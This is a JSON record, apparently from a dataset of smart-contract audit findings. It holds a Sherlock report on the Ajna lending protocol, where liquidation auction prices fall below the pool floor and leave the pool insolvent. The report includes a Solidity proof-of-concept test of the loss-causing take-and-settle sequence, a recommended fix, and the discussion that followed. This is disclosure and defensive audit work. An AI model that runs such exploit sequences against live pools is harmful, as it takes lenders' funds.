@@ -1,0 +1,104 @@
+{
+  "assignment": {
+    "category": "collateral",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "collateral.factor_manipulation"
+    ],
+    "subcategory": "factor_manipulation"
+  },
+  "finding": {
+    "auditfirm_id": "3",
+    "auditfirms_auditfirm": {
+      "logo_square": "sherlock_square.png",
+      "name": "Sherlock"
+    },
+    "bookmarked": false,
+    "content": "Source: https://github.com/sherlock-audit/2023-01-ajna-judging/issues/76 \n\n## Found by \nCRYP70\n\n## Summary\nWhen a borrower cannot pay their debt in an ERC20 pool, their position is liquidated and their assets enter an auction for other users to purchase small pieces of their assets. Because of the incentive that users wish to not pay above the standard market price for a token, users will generally wait until assets on auction are as cheap as possible to purchase however, this is flawed because this guarantees a loss for all lenders participating in the protocol with each user that is liquidated.\n\n## Vulnerability Detail\nConsider a situation where a user decides to short a coin through a loan and refuses to take the loss to retain the value of their position. When the auction is kicked off using the `kick()` function on this user, as time moves forward, the price for puchasing these assets becomes increasingly cheaper. These prices can fall through the floor price of the lending pool which will allow anybody to buy tokens for only a fraction of what they were worth originally leading to a state where the pool cant cover the debt of the user who has not paid their loan back with interest. The issue lies in the `_auctionPrice()` function of the `Auctions.sol` contract which calculates the price of the auctioned assets for the taker. This function does not consider the floor price of the pool. The proof of concept below outlines this scenario:\n\n*Proof of Concept:*\n```solidity\n    function testInsolvency() public {\n        \n        // ============== Setup Scenario ==============\n        uint256 interestRateOne = 0.05 * 10**18;           // Collateral  // Quote (loaned token, short position)\n        address poolThreeAddr = erc20PoolFactory.deployPool(address(dai), address(weth), interestRateOne);\n        ERC20Pool poolThree = ERC20Pool(address(poolThreeAddr));\n        vm.label(poolThreeAddr, \"DAI / WETH Pool Three\");\n\n        // Setup scenario and send liquidity providers some tokens\n        vm.startPrank(address(daiDoner));\n        dai.transfer(address(charlie), 3200 ether);\n        vm.stopPrank();\n\n        vm.startPrank(address(wethDoner));\n        weth.transfer(address(bob), 1000 ether);\n        vm.stopPrank();\n\n        // ==============================================\n\n\n        // Note At the time (24/01/2023) of writing ETH is currently 1,625.02 DAI,\n        // so this would be a popular bucket to deposit in.\n\n        // Start Scenario\n        // The lower dowm we go the cheaper wETH becomes - At a concentrated fenwick index of 5635, 1 wETH = 1600 DAI (Approx real life price)\n        uint256 fenwick = 5635;\n\n        vm.startPrank(address(alice));\n        weth.deposit{value: 2 ether}();\n        weth.approve(address(poolThree), 2.226 ether);\n        poolThree.addQuoteToken(2 ether, fenwick); \n        vm.stopPrank();\n\n        vm.startPrank(address(bob));\n        weth.deposit{value: 9 ether}();\n        weth.approve(address(poolThree), 9 ether);\n        poolThree.addQuoteToken(9 ether, fenwick); \n        vm.stopPrank();\n\n        assertEq(weth.balanceOf(address(poolThree)), 11 ether);\n\n\n        // ======================== start testing ========================\n\n        vm.startPrank(address(bob));\n        bytes32 poolSubsetHashes = keccak256(\"ERC20_NON_SUBSET_HASH\");\n        IPositionManagerOwnerActions.MintParams memory mp = IPositionManagerOwnerActions.MintParams({\n            recipient: address(bob),\n            pool: address(poolThree),\n            poolSubsetHash: poolSubsetHashes\n        });\n        positionManager.mint(mp);\n        positionManager.setApprovalForAll(address(rewardsManager), true);\n        rewardsManager.stake(1);\n        vm.stopPrank();\n\n\n        assertEq(dai.balanceOf(address(charlie)), 3200 ether);\n        vm.startPrank(address(charlie)); // Charlie runs away with the weth tokens\n        dai.approve(address(poolThree), 3200 ether);\n        poolThree.drawDebt(address(charlie), 2 ether, fenwick, 3200 ether);\n        vm.stopPrank();\n\n        vm.warp(block.timestamp + 62 days);\n\n\n        vm.startPrank(address(bob));\n        weth.deposit{value: 0.5 ether}();\n        weth.approve(address(poolThree), 0.5 ether);\n        poolThree.kick(address(charlie)); // Kick off liquidation\n        vm.stopPrank();\n\n        vm.warp(block.timestamp + 10 hours);\n\n        assertEq(weth.balanceOf(address(poolThree)), 9020189981190878108); // 9 ether\n\n\n        vm.startPrank(address(bob));\n        // Bob Takes a (pretend) flashloan of 1000 weth to get cheap dai tokens\n        weth.approve(address(poolThree), 1000 ether);\n        poolThree.take(address(charlie), 1000 ether , address(bob), \"\");\n        weth.approve(address(poolThree), 1000 ether);\n        poolThree.take(address(charlie), 1000 ether , address(bob), \"\");\n        weth.approve(address(poolThree), 1000 ether);\n        poolThree.take(address(charlie), 1000 ether , address(bob), \"\");\n        weth.approve(address(poolThree), 1000 ether);\n        poolThree.take(address(charlie), 1000 ether, address(bob), \"\");\n        \n        poolThree.settle(address(charlie), 100);\n        vm.stopPrank();\n\n\n        assertEq(weth.balanceOf(address(poolThree)), 9152686732755985308); // Pool balance is still 9 ether instead of 11 ether - insolvency. \n        assertEq(dai.balanceOf(address(bob)), 3200 ether); // The original amount that charlie posted as deposit\n\n\n        vm.warp(block.timestamp + 2 hours);\n        // users attempt to withdraw after shaken by a liquidation\n        vm.startPrank(address(alice));\n        poolThree.removeQuoteToken(2 ether, fenwick);\n        vm.stopPrank();\n\n        vm.startPrank(address(bob));\n        poolThree.removeQuoteToken(9 ether, fenwick);\n        vm.stopPrank();\n\n        assertEq(weth.balanceOf(address(bob)), 1007664981389220443074); // 1007 ether, originally 1009 ether\n        assertEq(weth.balanceOf(address(alice)), 1626148471550317418); // 1.6 ether, originally 2 ether\n\n    }\n```\n\n## Impact\nAn increase in borrowers who cant pay their debts back will result in a loss for all lenders. \n\n## Code Snippet\n- https://github.com/sherlock-audit/2023-01-ajna/blob/main/contracts/src/libraries/external/Auctions.sol#L1391-L1410\n\n## Tool used\n\nManual Review\n\n## Recommendation\nIt's recommended that the price of the assets on auction consider the fenwick(s) being used when determining the price of assets on loan and do not fall below that particular index. With this fix in place, the worst case scenario is that lenders can pruchase these assets for the price they were loaned out for allowing them to recover the loss. \n\n## Discussion\n\n**grandizzy**\n\nthis is a design choice. however we're reconsidering the auction implementation to use a floor price \n\n**hrishibhat**\n\nConsidering this issue a valid medium as there is a possible risk of funds lost for lenders under certain circumstances",
+    "contest_id": "32",
+    "contest_link": "https://app.sherlock.xyz/audits/contests/32",
+    "contest_prize_txt": "75000 USDC",
+    "finders_count": 1,
+    "firm_logo_square": "sherlock_square.png",
+    "firm_name": "Sherlock",
+    "general_score": 4,
+    "github_link": "https://github.com/sherlock-audit/2023-01-ajna-judging/issues/76",
+    "id": "6313",
+    "impact": "MEDIUM",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "CRYP70"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Lending Pool"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "Business Logic"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "Auction"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "46",
+    "protocol_name": "Ajna",
+    "protocols_protocol": {
+      "name": "Ajna",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Dexes"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Launchpad"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Synthetics"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 4,
+    "read": false,
+    "report_date": {},
+    "slug": "m-16-auction-timers-following-liquidity-can-fall-through-the-floor-price-causing-pool-insolvency-sherlock-ajna-ajna-git",
+    "source_link": "",
+    "sponsor_link": "",
+    "sponsor_name": "Ajna",
+    "summary": "\nA bug report has been filed on the ERC20 pool of the AJNA protocol which can cause pool insolvency. The issue is that when a borrower cannot pay their debt in an ERC20 pool, their position is liquidated and their assets enter an auction for other users to purchase small pieces of their assets. This incentivizes users to wait until assets on auction are as cheap as possible to purchase, however this is flawed because this guarantees a loss for all lenders participating in the protocol with each user that is liquidated. This is because the `_auctionPrice()` function of the `Auctions.sol` contract which calculates the price of the auctioned assets for the taker does not consider the floor price of the pool. As a result, it is possible for the asset to be purchased for a fraction of what it was worth originally, leading to a state where the pool cannot cover the debt of the user. \n\nThe impact of this bug is that an increase in borrowers who cannot pay their debts back will result in a loss for all lenders. The code snippet for this issue can be found at https://github.com/sherlock-audit/2023-01-ajna/blob/main/contracts/src/libraries/external/Auctions.sol#L1391-L1410. Manual review was used to identify the bug.\n\nThe recommendation is that the price of the assets on auction should consider the fenwick(s) being used when determining the price of assets on loan and do not fall below that particular index. This will allow lenders to purchase the assets for the price they were loaned out for, allowing them to recover the loss. \n\nThe discussion on this issue included grandizzy who stated that this is a design choice, however they are reconsidering the auction implementation to use a floor price. Hrishibhat also considered this issue a valid medium as there is a possible risk of funds lost for lenders under certain circumstances.",
+    "title": "M-16: Auction timers following liquidity can fall through the floor price causing pool insolvency"
+  }
+}
